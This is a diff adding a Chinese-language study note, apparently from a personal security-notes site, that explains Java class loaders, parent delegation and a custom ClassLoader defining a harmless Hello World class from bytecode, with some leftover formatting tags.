@@ -1,0 +1,462 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>类加载机制 · 月笔记</title>
+<meta name="description" content="ClassLoader（类加载机制） Java是一个依赖于JVM（java虚拟机）实现跨平台的开发语言。Java程序在运行前需要先编译成class文件，Java类初始化的时候后调用ClassLoader加载类字节码。ClassLoader会调用JVM的native方法来定义一个Class实例 Java类 Java是编译型语言，我们编写的j…">
+<meta property="og:title" content="类加载机制 · 月笔记">
+<meta property="og:description" content="ClassLoader（类加载机制） Java是一个依赖于JVM（java虚拟机）实现跨平台的开发语言。Java程序在运行前需要先编译成class文件，Java类初始化的时候后调用ClassLoader加载类字节码。ClassLoader会调用JVM的native方法来定义一个Class实例 Java类 Java是编译型语言，我们编写的j…">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="月笔记">
+<meta property="og:url" content="https://movon-ava.github.io/moon.github.io/notes/yomewmqg4p2rh0yy.html">
+<link rel="canonical" href="https://movon-ava.github.io/moon.github.io/notes/yomewmqg4p2rh0yy.html">
+<meta name="theme-color" content="#f4f7ff" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#0d1128" media="(prefers-color-scheme: dark)">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Cdefs%3E%3ClinearGradient id='g' x1='0' y1='0' x2='1' y2='1'%3E%3Cstop offset='0' stop-color='%233aa9f0'/%3E%3Cstop offset='1' stop-color='%23ff7fb0'/%3E%3C/linearGradient%3E%3C/defs%3E%3Crect width='32' height='32' rx='9' fill='url(%23g)'/%3E%3Cpath d='M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z' fill='%23121a33'/%3E%3Cpath d='M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z' fill='%23121a33'/%3E%3Ccircle cx='13.1' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='18.9' cy='17.6' r='2.2' fill='%23fff'/%3E%3Ccircle cx='13.1' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Ccircle cx='18.9' cy='18.1' r='1.1' fill='%23121a33'/%3E%3Cpath d='M16 20.6l.9 1.1-.9 1.1-.9-1.1z' fill='%23ff9cc0'/%3E%3C/svg%3E">
+<script>try{var de=document.documentElement;de.classList.add("js");if(/[?&]motion=off/.test(location.search))de.classList.add("no-motion");var q=(location.search.match(/[?&]theme=(dark|light)/)||[])[1];var t=q||localStorage.getItem('dsh-theme');if(t!=='dark'&&t!=='light'){t=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}document.documentElement.dataset.theme=t;}catch(e){}</script>
+<link rel="stylesheet" href="../assets/style.css">
+<script>window.__ROOT__="../";window.__SITE__={"title": "月笔记"};</script>
+</head>
+<body class="page-post">
+<div class="scroll-progress" id="scrollProgress"></div>
+<header class="nav" id="siteNav">
+  <a class="brand" href="../index.html" aria-label="回到首页">
+    <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+    <span class="brand-text"><b>月笔记</b><i>moonlight · notes</i></span>
+  </a>
+  <nav class="nav-links"><a href="../index.html">首页</a><a href="../notes/index.html" class="active">全部笔记</a><a href="../about.html">关于</a></nav>
+  <div class="nav-actions">
+    <button class="icon-btn" id="searchBtn" type="button" aria-label="搜索" title="搜索 (Ctrl / ⌘ + K)"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></button>
+    <button class="icon-btn" id="themeBtn" type="button" aria-label="切换深浅色" title="切换深浅色">
+      <span class="icon-sun"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"><circle cx="12" cy="12" r="4.2"/><path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.4 5.4l1.6 1.6M17 17l1.6 1.6M18.6 5.4L17 7M7 17l-1.6 1.6"/></svg></span><span class="icon-moon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"><path d="M20 14.5A8.2 8.2 0 0 1 9.5 4a8.4 8.4 0 1 0 10.5 10.5z"/></svg></span>
+    </button>
+  </div>
+</header>
+<main class="site-main">
+<article class="article" id="top">
+  <div class="article-head">
+    <nav class="crumbs" aria-label="面包屑">
+      <a href="../index.html">首页</a><span>/</span>
+      <a href="index.html?cat=运行时安全">运行时安全</a>
+      <span>/</span><span class="crumb-current">运行时安全 / JVM</span>
+    </nav>
+    <h1>类加载机制</h1>
+    <div class="article-meta">
+      <span>2026-07-13</span><span class="dot">·</span>
+      <span>2.4 万字</span><span class="dot">·</span>
+      <span>约 52 分钟</span>
+      <a class="source" href="https://www.yuque.com/jiangyueshi-xoot8/eptvim/yomewmqg4p2rh0yy" target="_blank" rel="noopener noreferrer">语雀原文 ↗</a>
+    </div>
+  </div>
+  <div class="article-body" id="articleBody">
+<h2 id="classloader类加载机制">ClassLoader（类加载机制）<a class="anchor" href="#classloader类加载机制" aria-hidden="true">#</a></h2>
+<p>Java是一个依赖于JVM（java虚拟机）实现跨平台的开发语言。Java程序在运行前需要先编译成class文件，Java类初始化的时候后调用ClassLoader加载类字节码。ClassLoader会调用JVM的native方法来定义一个Class实例</p>
+<h3 id="java类">Java类<a class="anchor" href="#java类" aria-hidden="true">#</a></h3>
+<p>Java是编译型语言，我们编写的java文件需要编译成class文件后才能够被JVM运行</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">package moon5.fun.sec.classloder;
+
+public class TestHelloWorld {
+    
+    public String helloWorld() {
+        return &quot;Hello World!&quot;;
+    }
+    
+}</code></pre></figure>
+<p>编译：javac   java文件名</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770773975989-9a129f67-ff75-4cf9-9d05-910b6a2054ea.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>我们可以通过JDK自带的 javap 命令反汇编class文件对应的java类</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770774132143-f353ad4d-3d55-4433-a5da-195146570771.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h3 id="类加载器">类加载器<a class="anchor" href="#类加载器" aria-hidden="true">#</a></h3>
+<hr class="rule">
+<p>虚拟机设计团队把类加载阶段中的“通过一个类的全限定名来获取此类的二进制字节流”这个动作放到 Java 虚拟机外部去实现，以便让应用程序自己决定如何去获取所需要的类。实现这个动作的代码模块称为“类加载器”。  </p>
+<p>一切的Java类都必须经过JVM加载后才能运行，而ClassLoader的主要作用就是Java类文件的加载。</p>
+<p><strong>&lt;font style="color:rgb(31, 35, 40);"&gt;启动类加载器(Bootstrap ClassLoader):&lt;/font&gt;</strong></p>
+<font style="color:rgb(31, 35, 40);">这个类加载器负责将\lib目录下的类库加载到虚拟机内存中,用来加载java的核心库,此类加载器并不继承于java.lang.ClassLoader,不能被java程序直接调用,代码是使用C++编写的.是虚拟机自身的一部分.</font>
+<p><strong>&lt;font style="color:rgb(31, 35, 40);"&gt;扩展类加载器(Extendsion ClassLoader):&lt;/font&gt;</strong></p>
+<font style="color:rgb(31, 35, 40);">这个类加载器负责加载\lib\ext目录下的类库,用来加载java的扩展库,开发者可以直接使用这个类加载器.</font>
+<p><strong>&lt;font style="color:rgb(31, 35, 40);"&gt;应用程序类加载器(Application ClassLoader):&lt;/font&gt;</strong></p>
+<font style="color:rgb(31, 35, 40);">这个类加载器负责加载用户类路径(CLASSPATH)下的类库,一般我们编写的java类都是由这个类加载器加载,这个类加载器是CLassLoader中的getSystemClassLoader()方法的返回值,所以也称为系统类加载器.一般情况下这就是系统默认的类加载器.</font>
+<font style="color:rgb(31, 35, 40);">除此之外,我们还可以加入自己定义的类加载器,以满足特殊的需求,需要继承java.lang.ClassLoader类.</font>
+<font style="color:rgb(31, 35, 40);"></font>
+<p>要注意，我们在尝试获取被Bootstrap ClassLoader类加载器加载的类（基本类）的CLassLoader时候都会返回null</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class ClassloderTest {
+    public static void main(String[] args) throws Exception{
+        System.out.println(int.class.getClassLoader());
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770794599265-9e727421-684b-400f-ac06-e110caa8e708.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<hr class="rule">
+<p><strong>类加载器核心方法</strong></p>
+<ol><li><code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;loadClass&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;（加载指定的Java类）&lt;/font&gt;</li><li><code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;findClass&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;（查找指定的Java类）&lt;/font&gt;</li><li><code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;findLoadedClass&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;（查找JVM已经加载过的类）&lt;/font&gt;</li><li><code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;defineClass&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;（定义一个Java类）&lt;/font&gt;</li><li><code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;resolveClass&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;（链接指定的Java类）&lt;/font&gt;</li></ol>
+<hr class="rule">
+<h4 id="classloader类加载流程">CLassLoader类加载流程<a class="anchor" href="#classloader类加载流程" aria-hidden="true">#</a></h4>
+<p><code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;加载&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;com.anbai.sec.classloader.TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;loadClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;重要流程如下：&lt;/font&gt;</p>
+<ol><li><code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;会调用&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;public Class&lt;?&gt; loadClass(String name)&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法加载&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;com.anbai.sec.classloader.TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类。&lt;/font&gt;</li><li>&lt;font style="color:rgb(51, 51, 51);"&gt;调用&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;findLoadedClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法检查&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类是否已经初始化，如果JVM已初始化过该类则直接返回类对象。&lt;/font&gt;</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770777954685-e9f226ff-c26e-481e-957d-446be67b2497.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li>&lt;font style="color:rgb(51, 51, 51);"&gt;如果创建当前&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;时传入了父类加载器（&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;new ClassLoader(父类加载器)&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;）就使用父类加载器加载&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类，否则使用JVM的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;Bootstrap ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;加载。&lt;/font&gt;</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770778034505-e9f4f41c-3ae5-465c-8eb0-f6c94b5394fb.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li>&lt;font style="color:rgb(51, 51, 51);"&gt;如果上一步无法加载&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类，那么调用自身的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;findClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法尝试加载&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类。&lt;/font&gt;</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770778084035-2fd4b0da-2380-4b1c-ae86-633c7ed5b1de.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li>&lt;font style="color:rgb(51, 51, 51);"&gt;如果当前的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;ClassLoader&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;没有重写了&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;findClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法，那么直接返回类加载失败异常。如果当前类重写了&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;findClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法并通过传入的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;com.anbai.sec.classloader.TestHelloWorld&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类名找到了对应的类字节码，那么应该调用&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;defineClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法去JVM中注册该类。&lt;/font&gt;</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770778307329-3181e7fd-27f1-4ab7-9776-cebf67593cd0.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li>&lt;font style="color:rgb(51, 51, 51);"&gt;如果调用loadClass的时候传入的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;resolve&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;参数为true，那么还需要调用&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;resolveClass&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法链接类，默认为false。&lt;/font&gt;</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770778239659-9f9658ee-8e1f-43e0-a4ad-30e4ca41ebcb.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li>&lt;font style="color:rgb(51, 51, 51);"&gt;返回一个被JVM加载后的&lt;/font&gt;<code>&lt;font style=&quot;background-color:rgb(247, 247, 247);&quot;&gt;java.lang.Class&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;类对象。&lt;/font&gt;</li></ol>
+<hr class="rule">
+<h4 id="类的唯一性">类的唯一性<a class="anchor" href="#类的唯一性" aria-hidden="true">#</a></h4>
+<font style="color:rgb(31, 35, 40);">类加载器虽然只用于实现类的加载动作，但是对于任意一个类，都需要由加载它的类加载器和这个类本身共同确立其在Java虚拟机中的</font>**<font style="color:rgb(31, 35, 40);">唯一性</font>**<font style="color:rgb(31, 35, 40);">。通俗的说，JVM中两个类是否“相等”，首先就必须是同一个类加载器加载的，否则，即使这两个类来源于同一个Class文件，被同一个虚拟机加载，只要类加载器不同，那么这两个类必定是不相等的。</font>
+<font style="color:rgb(31, 35, 40);">这里的“相等”，包括代表类的Class对象的equals()方法、isAssignableFrom()方法、isInstance()方法的返回结果，也包括使用instanceof关键字做对象所属关系判定等情况。</font>
+<font style="color:rgb(31, 35, 40);">以下代码说明了不同的类加载器对instanceof关键字运算的结果的影响。</font>
+<hr class="rule">
+<h4 id="双亲委派模型">双亲委派模型<a class="anchor" href="#双亲委派模型" aria-hidden="true">#</a></h4>
+<p>双亲委派模型其实就是一种类加载器的层次关系。该模型要求除了顶层的启动类加载器外，其他的类加载器都要有自己的父类加载器</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770779509932-c8dda0c6-c76e-43b8-9d53-9547f408ed1c.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li><strong>工作过程</strong></li><li>一个AppClassLoader查找资源时，先看看缓存是否有，缓存有从缓存中获取，否则委托给父加载器。</li><li>递归，重复第1部的操作。</li><li>如果ExtClassLoader也没有加载过，则由BootstrapClassLoader出面，它首先查找缓存，如果没有找到的话，就去找自己的规定的路径下，也就是sun.mic.boot.class下面的路径。找到就返回，没有找到，让子加载器自己去找。</li><li>BootstrapClassLoader如果没有查找成功，则ExtClassLoader自己在java.ext.dirs路径中去查找，查找成功就返回，查找不成功，再向下让子加载器找。</li><li>ExtClassLoader查找不成功，AppClassLoader就自己查找，在java.class.path路径下查找。找到就返回。如果没有找到就让子类找，如果没有子类会怎么样？抛出各种异常。</li></ol>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770794166670-4e67434f-8ed2-40c9-94e3-0793ec10ec24.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<ol><li><strong>好处</strong></li><li>使得 Java 类随着它的类加载器一起具有一种带有优先级的层次关系，从而使得基础类得到统一。 例如 java.lang.Object 存放在 rt.jar 中，如果编写另外一个 java.lang.Object 并放到 ClassPath 中，程序可以编译通过。由于双亲委派模型的存在，所以在 rt.jar 中的 Object 比在 ClassPath 中的 Object 优先级更高，这是因为 rt.jar 中的 Object 使用的是启动类加载器，而 ClassPath 中的 Object 使用的是应用程序类加载器。rt.jar 中的 Object 优先级更高，那么程序中所有的 Object 都是这个 Object。&lt;font style="color:rgb(31, 35, 40);"&gt;因此，如果开发者尝试编写一个与rt.jar类库中重名的Java类，可以正常编译，但是永远无法被加载运行。&lt;/font&gt;</li><li>避免了多份同样字节码的加载，内存是宝贵的，没必要保存相同的两份 Class 对象，例如 System.out.println() ，实际我们需要一个 System 的 Class 对象，并且只需要一份，如果不使用委托机制，而是自己加载自己的，那么类 A 打印的时候就会加载一份 System 字节码，类 B 打印的时候又会加载一份 System 字节码。而使用委托机制就可以有效的避免这个问题。</li></ol>
+<hr class="rule">
+<ol><li><strong>实现</strong></li></ol>
+<p>双亲委派模型对于保证 Java 程序的稳定运作很重要，但它的实现却非常的简单，实现双亲委派的代码都集中在 java.lang.ClassLoader 的 loadClass() 方法中。如下所示</p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">  protected Class&lt;?&gt; loadClass(String name, boolean resolve)
+      throws ClassNotFoundException
+  {
+      synchronized (getClassLoadingLock(name)) {
+          // First, check if the class has already been loaded
+          Class&lt;?&gt; c = findLoadedClass(name);
+          if (c == null) {
+              long t0 = System.nanoTime();
+              try {
+                  if (parent != null) {
+                      c = parent.loadClass(name, false);
+                  } else {
+                      c = findBootstrapClassOrNull(name);
+                  }
+              } catch (ClassNotFoundException e) {
+                  // ClassNotFoundException thrown if class not found
+                  // from the non-null parent class loader
+              }
+
+              if (c == null) {
+                  // If still not found, then invoke findClass in order
+                  // to find the class.
+                  long t1 = System.nanoTime();
+                  c = findClass(name);
+
+                  // this is the defining class loader; record the stats
+                  sun.misc.PerfCounter.getParentDelegationTime().addTime(t1 - t0);
+                  sun.misc.PerfCounter.getFindClassTime().addElapsedTimeFrom(t1);
+                  sun.misc.PerfCounter.getFindClasses().increment();
+              }
+          }
+          if (resolve) {
+              resolveClass(c);
+          }
+          return c;
+      }
+  }</code></pre></figure>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class ClassloderTest {
+
+    public static void main(String[] args) throws Exception{
+        System.out.println(ClassloderTest.class.getClassLoader());
+        System.out.println(ClassloderTest.class.getClassLoader().getParent());
+        System.out.println(ClassloderTest.class.getClassLoader().getParent().getParent());
+    }
+
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770794470022-dbb44362-26af-459d-a9d8-73ceff67d27a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h4 id="自定义类加载器">自定义类加载器<a class="anchor" href="#自定义类加载器" aria-hidden="true">#</a></h4>
+<font style="color:rgb(31, 35, 40);">若要实现自定义类加载器，只需要继承java.lang.ClassLoader 类，并且重写其findClass()方法即可。java.lang.ClassLoader 类的基本职责就是根据一个指定的类的名称，找到或者生成其对应的字节代码，然后从这些字节代码中定义出一个 Java 类，即 java.lang.Class 类的一个实例。除此之外，ClassLoader 还负责加载 Java 应用所需的资源，如图像文件和配置文件等</font>
+<p><strong>自定义步骤</strong></p>
+<ol><li>编写一个类继承自CLassLoader类</li><li>复写findClass方法</li><li>在findClass方法中调用defineClass方法</li></ol>
+<p><strong>示例1：通过自定义类加载器加载</strong><strong>TestHelloWorld类的字节码</strong><strong>，再通过反射调用其中的helloWorld方法</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1770797449613-5c6e03b6-b0a9-4340-82fd-ad6b22fb6ef1.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="text"><figcaption><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-text">public class ClassloderTest {
+    public static void main(String[] args) throws Exception{
+
+        HelloClassloader loader = new HelloClassloader();
+        Class&lt;?&gt; aClass = loader.loadClass(&quot;moon5.fun.sec.classloder.TestHelloWorld&quot;);
+        Object o = aClass.newInstance();
+        Method helloWorld = aClass.getDeclaredMethod(&quot;helloWorld&quot;);
+        String hello = (String) helloWorld.invoke(o, null);
+        System.out.println(hello);
+
+    }
+}
+
+class HelloClassloader extends ClassLoader {
+    //定义类全限定名
+    public static String testClassName = &quot;moon5.fun.sec.classloder.TestHelloWorld&quot;;
+    //类的字节码
+    public byte[] testClassBytes = new byte[]{-54, -2, -70, -66, 0, 0, 0, 52, 0, 20, 10, 0, 4, 0, 16, 8, 0, 17, 7, 0, 18, 7, 0, 19, 1, 0, 6, 60, 105, 110, 105, 116, 62, 1, 0, 3, 40, 41, 86, 1, 0, 4, 67, 111, 100, 101, 1, 0, 15, 76, 105, 110, 101, 78, 117, 109, 98, 101, 114, 84, 97, 98, 108, 101, 1, 0, 18, 76, 111, 99, 97, 108, 86, 97, 114, 105, 97, 98, 108, 101, 84, 97, 98, 108, 101, 1, 0, 4, 116, 104, 105, 115, 1, 0, 41, 76, 109, 111, 111, 110, 53, 47, 102, 117, 110, 47, 115, 101, 99, 47, 99, 108, 97, 115, 115, 108, 111, 100, 101, 114, 47, 84, 101, 115, 116, 72, 101, 108, 108, 111, 87, 111, 114, 108, 100, 59, 1, 0, 10, 104, 101, 108, 108, 111, 87, 111, 114, 108, 100, 1, 0, 20, 40, 41, 76, 106, 97, 118, 97, 47, 108, 97, 110, 103, 47, 83, 116, 114, 105, 110, 103, 59, 1, 0, 10, 83, 111, 117, 114, 99, 101, 70, 105, 108, 101, 1, 0, 19, 84, 101, 115, 116, 72, 101, 108, 108, 111, 87, 111, 114, 108, 100, 46, 106, 97, 118, 97, 12, 0, 5, 0, 6, 1, 0, 12, 72, 101, 108, 108, 111, 32, 87, 111, 114, 108, 100, 33, 1, 0, 39, 109, 111, 111, 110, 53, 47, 102, 117, 110, 47, 115, 101, 99, 47, 99, 108, 97, 115, 115, 108, 111, 100, 101, 114, 47, 84, 101, 115, 116, 72, 101, 108, 108, 111, 87, 111, 114, 108, 100, 1, 0, 16, 106, 97, 118, 97, 47, 108, 97, 110, 103, 47, 79, 98, 106, 101, 99, 116, 0, 33, 0, 3, 0, 4, 0, 0, 0, 0, 0, 2, 0, 1, 0, 5, 0, 6, 0, 1, 0, 7, 0, 0, 0, 47, 0, 1, 0, 1, 0, 0, 0, 5, 42, -73, 0, 1, -79, 0, 0, 0, 2, 0, 8, 0, 0, 0, 6, 0, 1, 0, 0, 0, 3, 0, 9, 0, 0, 0, 12, 0, 1, 0, 0, 0, 5, 0, 10, 0, 11, 0, 0, 0, 1, 0, 12, 0, 13, 0, 1, 0, 7, 0, 0, 0, 45, 0, 1, 0, 1, 0, 0, 0, 3, 18, 2, -80, 0, 0, 0, 2, 0, 8, 0, 0, 0, 6, 0, 1, 0, 0, 0, 6, 0, 9, 0, 0, 0, 12, 0, 1, 0, 0, 0, 3, 0, 10, 0, 11, 0, 0, 0, 1, 0, 14, 0, 0, 0, 2, 0, 15};
+
+    @Override
+    protected Class&lt;?&gt; findClass(String name) throws ClassNotFoundException {
+
+        if (name.equals(testClassName)) {
+            return defineClass(testClassName,testClassBytes,0,testClassBytes.length);
+        }
+
+        return super.findClass(name);
+    }
+}</code></pre></figure>
+<p><strong>示例2：编写一个自定义CLassLoader，默认加载自定义路径下的jar包和资源</strong></p>
+<hr class="rule">
+<h3 id="ltfont-stylecolorrgb31-35-40gtjava类动态加载方式ltfontgt">&lt;font style="color:rgb(31, 35, 40);"&gt;Java类动态加载方式&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb31-35-40gtjava类动态加载方式ltfontgt" aria-hidden="true">#</a></h3>
+<font style="color:rgb(31, 35, 40);">Java类加载方式分为</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">显式</font>`<font style="color:rgb(31, 35, 40);">和</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">隐式</font>`<font style="color:rgb(31, 35, 40);">,</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">显式</font>`<font style="color:rgb(31, 35, 40);">即我们通常使用</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">Java反射</font>`<font style="color:rgb(31, 35, 40);">或者</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">ClassLoader</font>`<font style="color:rgb(31, 35, 40);">来动态加载一个类对象，而</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">隐式</font>`<font style="color:rgb(31, 35, 40);">指的是</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">类名.方法名()</font>`<font style="color:rgb(31, 35, 40);">或</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">new</font>`<font style="color:rgb(31, 35, 40);">类实例。</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">显式</font>`<font style="color:rgb(31, 35, 40);">类加载方式也可以理解为类动态加载，我们可以自定义类加载器去加载任意的类。</font>
